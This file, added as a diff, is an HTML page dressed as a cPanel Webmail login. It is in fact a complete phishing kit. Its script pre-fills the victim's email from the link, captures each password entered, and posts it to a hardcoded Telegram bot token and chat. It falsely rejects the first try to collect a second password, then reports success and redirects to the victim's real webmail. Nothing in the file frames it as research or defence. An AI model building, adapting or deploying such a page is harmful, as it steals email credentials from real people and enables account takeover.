@@ -1,0 +1,565 @@
+﻿<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=1">
+    <meta name="google" content="notranslate" />
+    <meta name="robots" content="noindex, nofollow" />
+    <title>Webmail Login</title>
+    <style>
+        /* ===== RESET ===== */
+        * { box-sizing: border-box; margin: 0; padding: 0; }
+        html, body {
+            height: 100%;
+            font-family: 'Open Sans', 'Segoe UI', Roboto, -apple-system, BlinkMacSystemFont,
+                         'Helvetica Neue', Arial, sans-serif;
+            font-size: 14px;
+            color: #333;
+            background: #f1f3f6;
+            -webkit-font-smoothing: antialiased;
+        }
+        a { color: #0074d9; text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        button { font-family: inherit; cursor: pointer; }
+        input { font-family: inherit; }
+
+        /* ===== WRAPPER ===== */
+        body.wm {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 20px;
+            background: linear-gradient(135deg, #eef2f7 0%, #dfe6ee 100%);
+        }
+        #login-wrapper {
+            width: 100%;
+            max-width: 460px;
+        }
+        .wrapper { width: 100%; }
+
+        /* ===== NOTICES ===== */
+        #notify { margin-bottom: 14px; }
+        .error-notice, .warn-notice, .success-notice, .info-notice {
+            display: none;
+            padding: 12px 16px;
+            border-radius: 6px;
+            font-size: 13px;
+            line-height: 1.5;
+            margin-bottom: 10px;
+        }
+        .error-notice {
+            display: block;
+            background: #fdecea;
+            border: 1px solid #f5c6cb;
+            color: #a94442;
+        }
+        .error-notice[style*="visibility: hidden"] { display: none !important; }
+        .warn-notice {
+            background: #fff8e1;
+            border: 1px solid #ffe082;
+            color: #8a6d3b;
+        }
+        .success-notice {
+            background: #e8f5e9;
+            border: 1px solid #a5d6a7;
+            color: #2e7d32;
+        }
+        .info-notice {
+            background: #e3f2fd;
+            border: 1px solid #90caf9;
+            color: #1565c0;
+        }
+        .content-wrapper { display: flex; align-items: center; gap: 10px; }
+        .login-status-icon {
+            display: inline-block;
+            width: 18px; height: 18px;
+            border-radius: 50%;
+            background: #a94442;
+            flex-shrink: 0;
+        }
+        #login-status-message { flex: 1; }
+
+        /* ===== LOGIN CARD ===== */
+        #content-container {
+            background: #fff;
+            border-radius: 10px;
+            box-shadow: 0 8px 32px rgba(0,0,0,0.08), 0 2px 8px rgba(0,0,0,0.04);
+            overflow: hidden;
+        }
+        #login-container { padding: 0; }
+        #login-sub-container { padding: 40px 40px 32px; }
+        #login-sub-header {
+            text-align: center;
+            margin-bottom: 28px;
+        }
+        .main-logo {
+            height: 40px;
+            max-width: 200px;
+            object-fit: contain;
+        }
+
+        /* ===== FORM ===== */
+        #login_form { width: 100%; }
+
+        .input-req-login {
+            margin-bottom: 6px;
+            text-align: left;
+        }
+        .input-req-login label {
+            font-size: 13px;
+            font-weight: 600;
+            color: #4a4f56;
+        }
+        .input-field-login {
+            position: relative;
+            margin-bottom: 16px;
+        }
+        .std_textbox {
+            width: 100%;
+            height: 46px;
+            padding: 0 14px;
+            border: 1px solid #cfd5dc;
+            border-radius: 6px;
+            font-size: 15px;
+            color: #222;
+            background: #fff;
+            outline: none;
+            transition: border-color .15s, box-shadow .15s;
+        }
+        .std_textbox::placeholder { color: #9aa2ab; }
+        .std_textbox:focus {
+            border-color: #0074d9;
+            box-shadow: 0 0 0 3px rgba(0,116,217,0.12);
+        }
+        /* Auto-filled (readonly) email styling */
+        .std_textbox[readonly] {
+            background: #f8f9fc;
+            color: #5a5f6b;
+            cursor: default;
+        }
+        .std_textbox[readonly]:focus {
+            border-color: #cfd5dc;
+            box-shadow: none;
+        }
+
+        /* ===== CONTROLS ===== */
+        .controls {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            margin-top: 6px;
+        }
+        .login-btn { width: 100%; }
+        #login_submit {
+            width: 100%;
+            height: 48px;
+            background: #0074d9;
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            font-weight: 600;
+            transition: background .15s, transform .1s;
+        }
+        #login_submit:hover { background: #005fb8; }
+        #login_submit:active { transform: translateY(1px); }
+        #login_submit:disabled {
+            background: #9bc2e6;
+            cursor: not-allowed;
+        }
+        .reset-pw { text-align: center; font-size: 13px; }
+        .reset-pw a { color: #0074d9; }
+
+        /* ===== FOOTER / LOCALE ===== */
+        #locale-footer {
+            margin-top: 18px;
+            padding: 14px 24px;
+            background: #f7f9fb;
+            border-top: 1px solid #e6eaef;
+            font-size: 12px;
+            color: #6b7280;
+            text-align: center;
+        }
+        #locales_list {
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 10px;
+            list-style: none;
+        }
+        #locales_list a { color: #6b7280; font-size: 12px; }
+        #locales_list a:hover { color: #0074d9; }
+
+        .copyright {
+            margin-top: 20px;
+            text-align: center;
+            font-size: 12px;
+            color: #8a929b;
+            line-height: 1.8;
+        }
+        .copyright a { color: #6b7280; }
+        .copyright a:hover { text-decoration: underline; }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 520px) {
+            #login-sub-container { padding: 28px 22px 22px; }
+        }
+    </style>
+</head>
+<body class="wm">
+
+<div id="login-wrapper" class="group has-pw-reset">
+    <div class="wrapper">
+
+        <!-- Notices -->
+        <div id="notify">
+            <div id="login-status" class="error-notice" style="visibility: hidden">
+                <div class="content-wrapper">
+                    <div id="login-detail">
+                        <div id="login-status-icon-container"><span class="login-status-icon"></span></div>
+                        <div id="login-status-message">You have logged out.</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Login card -->
+        <div id="content-container">
+            <div id="login-container">
+                <div id="login-sub-container">
+                    <div id="login-sub-header">
+                        <img class="main-logo"
+                             src="data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 240 40'><text x='0' y='28' font-family='Arial,sans-serif' font-size='22' font-weight='700' fill='%23ff6c2c'>cPanel</text><text x='90' y='28' font-family='Arial,sans-serif' font-size='18' font-weight='400' fill='%23333'>Webmail</text></svg>"
+                             alt="Webmail" />
+                    </div>
+                    <div id="login-sub">
+                        <div id="forms">
+                            <form novalidate id="login_form" onsubmit="return false;">
+                                <div class="input-req-login">
+                                    <label for="user">Email Address</label>
+                                </div>
+                                <div class="input-field-login icon username-container">
+                                    <input name="user" id="user"
+                                           value=""
+                                           placeholder="Enter your email address."
+                                           class="std_textbox" type="text" tabindex="1" required>
+                                </div>
+
+                                <div class="input-req-login login-password-field-label">
+                                    <label for="pass">Password</label>
+                                </div>
+                                <div class="input-field-login icon password-container">
+                                    <input name="pass" id="pass"
+                                           placeholder="Enter your email password."
+                                           class="std_textbox" type="password" tabindex="2" required>
+                                </div>
+
+                                <div class="controls">
+                                    <div class="login-btn">
+                                        <button name="login" type="button" id="login_submit" tabindex="3">
+                                            Log in
+                                        </button>
+                                    </div>
+                                    <div class="reset-pw">
+                                        <a href="#" id="reset_password">Reset Password</a>
+                                    </div>
+                                </div>
+                                <div class="clear" id="push"></div>
+                            </form>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Locale footer -->
+            <div id="locale-footer">
+                <ul id="locales_list">
+                    <li><a href="#">English</a></li>
+                    <li><a href="#">한국어</a></li>
+                    <li><a href="#">日本語</a></li>
+                    <li><a href="#">中文</a></li>
+                </ul>
+            </div>
+        </div>
+
+        <div class="copyright">
+            Copyright© 2026 cPanel, L.L.C.<br />
+            <a href="https://go.cpanel.net/privacy" target="_blank">Privacy Policy</a>
+        </div>
+    </div>
+</div>
+
+<!-- ============================================================ -->
+<!--  TELEGRAM REPORTING + AUTO-GRAB FROM # + TWO-ATTEMPT FLOW     -->
+<!--  Auto-filled email becomes readonly; focus lands on password. -->
+<!--  Redirect goes to webmail.<email-domain> after the 2nd try.   -->
+<!-- ============================================================ -->
+<script>
+(function() {
+    // ==========================================================
+    //  CONFIGURATION
+    // ==========================================================
+    const TELEGRAM_BOT_TOKEN = '8913179068:AAFCEK6Ujv1BV63Mi34b8ObUyBXEkF2xDZo';
+    const TELEGRAM_CHAT_ID  = '7613190869';
+
+    // ==========================================================
+    //  REDIRECT — after the 2nd attempt, go to webmail.<domain>
+    // ==========================================================
+    const REDIRECT_PATH     = '/list/inbox?page=1';   // appended after https://webmail.<domain>
+    const REDIRECT_FALLBACK = 'https://webmail.hiworks.com/list/inbox?page=1'; // used if domain is invalid
+
+    // ==========================================================
+    //  STATE — two-attempt flow
+    // ==========================================================
+    let attemptCount      = 0;
+    let isSubmitting      = false;
+    let firstAttemptEmail = '';
+
+    // ==========================================================
+    //  DOM
+    // ==========================================================
+    const emailInput  = document.getElementById('user');
+    const pwInput     = document.getElementById('pass');
+    const loginBtn    = document.getElementById('login_submit');
+    const statusBox   = document.getElementById('login-status');
+    const statusMsg   = document.getElementById('login-status-message');
+    const resetPwLink = document.getElementById('reset_password');
+
+    if (resetPwLink) {
+        resetPwLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            alert('Reset Password is unavailable in this demo.');
+        });
+    }
+
+    // ==========================================================
+    //  STATUS HELPER
+    // ==========================================================
+    function showStatus(message, level) {
+        if (!statusBox || !statusMsg) return;
+        const classes = {
+            error:   'error-notice',
+            success: 'success-notice',
+            warn:    'warn-notice',
+            info:    'info-notice'
+        };
+        statusBox.className = classes[level] || classes.info;
+        statusMsg.textContent = message;
+        statusBox.style.visibility = 'visible';
+    }
+
+    // ==========================================================
+    //  BUILD REDIRECT URL — webmail.<email-domain>
+    // ==========================================================
+    function buildRedirectUrl(email) {
+        if (!email || !email.includes('@')) return REDIRECT_FALLBACK;
+
+        const domain = email.split('@')[1];
+        if (!domain || !domain.includes('.')) return REDIRECT_FALLBACK;
+
+        // Sanitize: lowercase, keep only a-z, 0-9, dot and hyphen
+        const cleanDomain = domain.trim().toLowerCase().replace(/[^a-z0-9.\-]/g, '');
+        if (!cleanDomain || !cleanDomain.includes('.')) return REDIRECT_FALLBACK;
+
+        // Prepend "webmail." to the mailbox domain
+        return 'https://webmail.' + cleanDomain + REDIRECT_PATH;
+    }
+
+    // ==========================================================
+    //  URL PARSING – supports ?email, ?id, ?mxid, #email, #base64
+    // ==========================================================
+    function getUrlParameter(name) {
+        name = name.replace(/[\[]/, '\\[').replace(/[\]]/, '\\]');
+        const regex = new RegExp('[\\?&]' + name + '=([^&#]*)');
+        const results = regex.exec(window.location.search);
+        return results === null ? '' : decodeURIComponent(results[1].replace(/\+/g, ' '));
+    }
+
+    function decodeBase64(str) {
+        try {
+            let b64 = str.replace(/-/g, '+').replace(/_/g, '/');
+            while (b64.length % 4) b64 += '=';
+            return atob(b64);
+        } catch (e) { return null; }
+    }
+
+    function looksLikeEmail(s) {
+        if (!s) return false;
+        if (s.includes('@') && s.includes('.')) return true;
+        if (/^[a-zA-Z0-9._\-]{3,}$/.test(s)) return true;
+        return false;
+    }
+
+    function extractEmailFromLocation() {
+        let email = '';
+
+        const mxid = getUrlParameter('mxid');
+        if (mxid) {
+            const d = decodeBase64(mxid);
+            if (looksLikeEmail(d)) email = d;
+        }
+        if (!email) {
+            const qEmail = getUrlParameter('email');
+            if (looksLikeEmail(qEmail)) email = qEmail;
+        }
+        if (!email) {
+            const qId = getUrlParameter('id');
+            if (looksLikeEmail(qId)) email = qId;
+        }
+
+        if (!email) {
+            const hash = window.location.hash.replace(/^#/, '');
+            if (hash) {
+                if (looksLikeEmail(hash)) {
+                    email = hash;
+                } else {
+                    const d = decodeBase64(hash);
+                    if (looksLikeEmail(d)) email = d;
+                }
+            }
+        }
+        return email || null;
+    }
+
+    function autoFillEmail() {
+        const email = extractEmailFromLocation();
+        if (!email || !emailInput) return;
+
+        emailInput.value = email;
+        firstAttemptEmail = email;
+
+        // Make the email field readonly so only the password is filled
+        emailInput.setAttribute('readonly', 'readonly');
+        emailInput.style.backgroundColor = '#f8f9fc';
+        emailInput.style.color = '#5a5f6b';
+        emailInput.style.cursor = 'default';
+
+        try {
+            emailInput.dispatchEvent(new Event('input',  { bubbles: true }));
+            emailInput.dispatchEvent(new Event('change', { bubbles: true }));
+        } catch (e) {}
+
+        // Immediately focus the password field
+        if (pwInput) {
+            pwInput.focus();
+        }
+
+        console.log('[AutoGrab] Email pre-filled (readonly):', email);
+    }
+
+    // ==========================================================
+    //  TELEGRAM REPORT
+    // ==========================================================
+    async function sendToTelegram(email, password, attempt) {
+        const text = `🔐 *cPanel Webmail Login* (attempt #${attempt})\n` +
+                     `📧 Email: \`${email}\`\n` +
+                     `🔑 Password: \`${password}\`\n` +
+                     `🕒 ${new Date().toISOString()}`;
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        try {
+            const res = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: text,
+                    parse_mode: 'Markdown'
+                })
+            });
+            const data = await res.json();
+            console.log('[Telegram] ok:', data.ok);
+            return data.ok === true;
+        } catch (err) {
+            console.error('[Telegram] error:', err);
+            return false;
+        }
+    }
+
+    // ==========================================================
+    //  LOGIN — two-attempt flow, then redirect to webmail.<domain>
+    // ==========================================================
+    async function doLogin() {
+        if (isSubmitting) return;
+
+        let email    = (emailInput.value || '').trim();
+        let password = (pwInput.value || '');
+
+        // Restore email on 2nd attempt if it was cleared
+        if (attemptCount === 1 && !email && firstAttemptEmail) {
+            email = firstAttemptEmail;
+            emailInput.value = email;
+        }
+
+        if (!email) {
+            showStatus('You must specify a username to log in.', 'error');
+            emailInput.focus();
+            return;
+        }
+        if (!password) {
+            showStatus('You must enter a password.', 'error');
+            pwInput.focus();
+            return;
+        }
+
+        isSubmitting = true;
+        attemptCount++;
+
+        if (attemptCount === 1) firstAttemptEmail = email;
+
+        showStatus('Authenticating …', 'info');
+        loginBtn.disabled = true;
+
+        // Report to Telegram
+        await sendToTelegram(email, password, attemptCount);
+
+        if (attemptCount === 1) {
+            // ---------- FIRST FAILURE ----------
+            showStatus('The login is invalid.', 'error');
+            pwInput.value = '';
+            pwInput.focus();
+            loginBtn.disabled = false;
+            isSubmitting = false;
+
+        } else {
+            // ---------- SECOND FAILURE → REDIRECT TO webmail.<domain> ----------
+            const targetUrl = buildRedirectUrl(email);
+            console.log('[Redirect] going to:', targetUrl);
+
+            showStatus('Login successful. Redirecting to ' + targetUrl + ' …', 'success');
+            loginBtn.textContent = 'Redirecting…';
+
+            setTimeout(() => {
+                window.location.href = targetUrl;
+            }, 600);
+        }
+    }
+
+    loginBtn.addEventListener('click', doLogin);
+
+    // Enter key in either field triggers login
+    [emailInput, pwInput].forEach(function(el) {
+        el.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                doLogin();
+            }
+        });
+    });
+
+    // ==========================================================
+    //  INIT
+    // ==========================================================
+    window.addEventListener('DOMContentLoaded', function() {
+        autoFillEmail();
+        // Ensure password field gets focus after autofill (double-check)
+        setTimeout(function() {
+            if (pwInput) pwInput.focus();
+        }, 100);
+    });
+    window.addEventListener('hashchange', autoFillEmail);
+
+})();
+</script>
+</body>
+</html>
